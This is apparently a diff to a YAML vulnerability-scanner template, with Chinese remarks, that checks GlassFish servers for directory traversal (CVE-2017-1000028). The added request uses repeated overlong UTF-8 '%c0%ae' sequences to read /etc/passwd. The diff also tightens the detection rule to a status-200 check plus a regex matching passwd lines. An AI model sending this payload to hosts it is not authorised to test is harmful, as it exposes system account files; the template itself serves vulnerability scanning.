@@ -7,33 +7,26 @@ Enabled: true
 Level: high
 RequestConfigs:
   - Method: GET
-    Url: '/Resources/Security-Advisories/Advisories/TWSL2015-016/?fid=6904'
+    Url: /theme/META-INF/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd
     Headers: |-
-      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
-    Remark: '语料中的漏洞链接（已归一化为路径）'
-  - Method: GET
-    Url: '/theme/META-INF/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd，'
-    Headers: |-
-      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
-    Remark: '语料中的漏洞链接（已归一化为路径）'
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36
+    Remark: GlassFish 对超长 UTF-8 编码（%c0%ae）的目录穿越；原模板混入的公告页请求与路径尾部的中文逗号已移除
 MatchRules:
-  - MatchType: text
+  - MatchType: status
+    ResponseIndex: -100
+    Target: status
+    Condition: equals
+    Content: '200'
+    Logic: and
+  - MatchType: regex
     ResponseIndex: -100
     Target: body
-    Condition: contains_any
-    Content: |-
-      root:x:0:0:root:
-      root:!:0:0:
-      root:*:0:0:
-      daemon:x:1:1
-      [boot loader]
-      [extensions]
-      ; for 16-bit app support
-      WINDOWS=
-      /etc/passwd
+    Condition: match
+    Content: '(?m)^root:[^:\s]+:\d{1,5}:\d{1,5}:'
+    Logic: and
 TestDepth: single-domain
 Verification: unverified
-Confidence: 50
+Confidence: 85
 Author: TestSecScan
 CweId: 'CWE-22'
 CvssScore: '8.6'
@@ -69,12 +62,11 @@ Solution: |-
   对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
 AddTime: 2026-11-14T00:00:00+08:00
 References: |-
+  https://github.com/vulhub/vulhub/blob/master/glassfish/CVE-2017-1000028/README.zh-cn.md
+  判定依据：状态码 200 且响应体出现行首锚定的 passwd 账户行
   语料原文站内链接 https://poc.xsssql.com/index.php?aid=160737
-  http://your-ip:8080和http://your-ip:4848即可查看web页面。其中，8080端口是网站内容，4848端口是GlassFish管理中心。%3C/p%3E
-  https://file.xsssql.com/ueditor/php/upload/image/20250524/1748101631755953.png
-  https://www.yuque.com/mstir/xinyue-wiki/5c818675c5d2139cb9e5f254ea5bbdf5
 PocType: yaml
-PocNum: 2
+PocNum: 1
 Hash: ""
 DefaultLanguage: cn
 Languages:
